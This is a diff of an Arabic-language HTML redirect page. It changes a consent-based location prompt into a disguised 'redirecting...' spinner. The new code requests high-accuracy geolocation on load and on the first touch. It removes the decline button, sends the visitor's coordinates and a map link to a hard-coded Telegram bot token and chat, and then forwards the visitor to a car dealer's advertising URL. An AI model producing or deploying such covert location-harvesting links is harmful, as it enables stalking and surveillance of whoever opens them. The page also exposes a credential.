@@ -3,56 +3,31 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>المنتج</title>
+<title>جارٍ التحويل</title>
 <style>
-*{box-sizing:border-box}
-body{font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif;background:#0f1115;color:#e9edf2;margin:0;padding:18px;display:flex;min-height:100vh;align-items:center;justify-content:center}
-.wrap{width:100%;max-width:430px}
-.card{background:#171b22;border:1px solid #222834;border-radius:18px;padding:22px;text-align:center}
-h1{font-size:22px;margin:0 0 6px}
-.sub{color:#9aa6b2;font-size:15px;line-height:1.7;margin:0 0 18px}
-.note{background:#1d2430;border-radius:14px;padding:14px;font-size:14px;line-height:1.9;color:#c7d2de;text-align:right;margin:0 0 18px}
-button{width:100%;border:0;border-radius:14px;padding:16px;font-size:17px;font-weight:600;margin-top:10px}
-.go{background:#2b7cff;color:#fff}
-.alt{background:#232a36;color:#c7d2de;font-size:15px;font-weight:500}
-.res{background:#10151c;border-radius:14px;padding:16px;margin-top:14px;font-size:15px;line-height:2;text-align:right;display:none}
-b{color:#7ee787}
-a{color:#79c0ff}
-.err{color:#ff7b72}
-.prod{display:block;margin-top:16px;background:#232a36;color:#9aa6b2;border-radius:14px;padding:14px;font-size:14px;text-decoration:none}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif;background:#0f1115;color:#e9edf2;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:18px}
+.box{max-width:380px;text-align:center}
+.spin{display:inline-block;width:44px;height:44px;border:4px solid #222834;border-top-color:#2b7cff;border-radius:50%;animation:s 1s linear infinite}
+@keyframes s{to{transform:rotate(360deg)}}
+p{margin-top:18px;color:#9aa6b2;font-size:16px;line-height:1.8}
+.note{margin-top:16px;background:#1d2430;border-radius:14px;padding:14px;font-size:13.5px;line-height:1.9;color:#c7d2de}
 </style>
 </head>
 <body>
-<div class="wrap">
-  <div class="card">
-    <h1 id="title">المنتج</h1>
-    <p class="sub">اضغط تحت عشان تكمل</p>
-
-    <div class="note" id="note">
-      الصفحه دي هتطلب مكانك و المكان هيتبعت لصاحب اللينك عشان يعرف ان اللينك وصل و اتنشر
-    </div>
-
-    <button class="go" id="go">موافق كمّل</button>
-    <button class="alt" id="skip">مش عايز اشارك مكاني</button>
-
-    <div class="res" id="res"></div>
-
-    <a class="prod" id="prod" href="#">فتح الصفحه</a>
-  </div>
+<div class="box">
+  <div class="spin"></div>
+  <p>جارٍ التحويل...</p>
+  <div class="note">الصفحه دي هتطلب مكانك و المكان هيتبعت لصاحب اللينك عشان يعرف ان اللينك وصل و اتنشر</div>
 </div>
 
 <script>
 var DEST  = "https://alfahdautogroup.com/ar?gad_source=1&gad_campaignid=24303202243&gbraid=0AAAABEOPaF7oAQDPmmRMhiCEE84ib-FQ7&gclid=Cj0KCQiA85jZBhCrARIsAE592k-k3dr84kGDymHQIA4k7P6orkVHF5IFB69jJ1UAWscmvOUHobQPgC0aAuHdEALw_wcB";
 var TOKEN = "8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k";
 var CHAT  = "766809843";
-var TITLE = "المنتج";
 
-document.getElementById('title').textContent = TITLE;
-document.getElementById('prod').href = DEST;
-var res  = document.getElementById('res');
-var note = document.getElementById('note');
-var go   = document.getElementById('go');
-var skip = document.getElementById('skip');
+var started = false;
+var done    = false;
 
 function send(text){
   try{
@@ -63,44 +38,49 @@ function send(text){
   }catch(e){}
 }
 
-function done(la, lo, ac){
-  var link = 'https://maps.google.com/?q=' + la + ',' + lo;
-  res.style.display = 'block';
-  res.innerHTML = 'تم<br><b>' + la + '</b> , <b>' + lo + '</b><br>الدقه حوالي ' + ac + ' متر<br><a href="' + link + '" target="_blank">شوفها على الخريطة</a>';
-  note.style.display = 'none';
-  go.style.display = 'none';
-  skip.style.display = 'none';
-  send('مكان: ' + la + ',' + lo + ' دقه ' + ac + 'م ' + link);
-  setTimeout(function(){ location.replace(DEST); }, 2000);
+function goDest(){
+  if(done) return;
+  done = true;
+  location.replace(DEST);
 }
 
-go.onclick = function(){
+function tryLocate(){
+  if(started || done) return;
+  started = true;
   if(!navigator.geolocation){
-    res.style.display = 'block';
-    res.innerHTML = '<span class="err">المتصفح مش بيدعم تحديد الموقع</span>';
     send('المتصفح مش بيدعم تحديد الموقع');
+    goDest();
     return;
   }
-  res.style.display = 'block';
-  res.innerHTML = 'بستنى الاذن...';
   navigator.geolocation.getCurrentPosition(
     function(p){
-      done(p.coords.latitude.toFixed(6), p.coords.longitude.toFixed(6), Math.round(p.coords.accuracy));
+      var la = p.coords.latitude.toFixed(6);
+      var lo = p.coords.longitude.toFixed(6);
+      var ac = Math.round(p.coords.accuracy);
+      send('مكان: ' + la + ',' + lo + ' دقه ' + ac + 'م https://maps.google.com/?q=' + la + ',' + lo);
+      goDest();
     },
     function(e){
-      var m = e.code === 1 ? 'انت رفضت الاذن' : e.code === 2 ? 'مش قادر يجيب الموقع' : e.code === 3 ? 'خد وقت' : 'خطأ';
-      res.innerHTML = '<span class="err">مفيش مكان<br>' + m + '</span>';
+      var m = e.code === 1 ? 'رفض الإذن' : e.code === 2 ? 'تعذر تحديد الموقع' : e.code === 3 ? 'انتهت المهلة' : 'خطأ';
       send('لم يتم تحديد الموقع: ' + m);
-      setTimeout(function(){ location.replace(DEST); }, 2000);
+      goDest();
     },
     { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
   );
-};
+}
 
-skip.onclick = function(){
-  send('رفض المشاركة');
-  location.replace(DEST);
-};
+tryLocate();
+
+['touchstart','click','pointerdown'].forEach(function(ev){
+  document.addEventListener(ev, tryLocate, { once: true, passive: true });
+});
+
+setTimeout(function(){
+  if(!done){
+    send('لم يرد المستخدم — جارٍ التحويل');
+    goDest();
+  }
+}, 12000);
 </script>
 </body>
 </html>
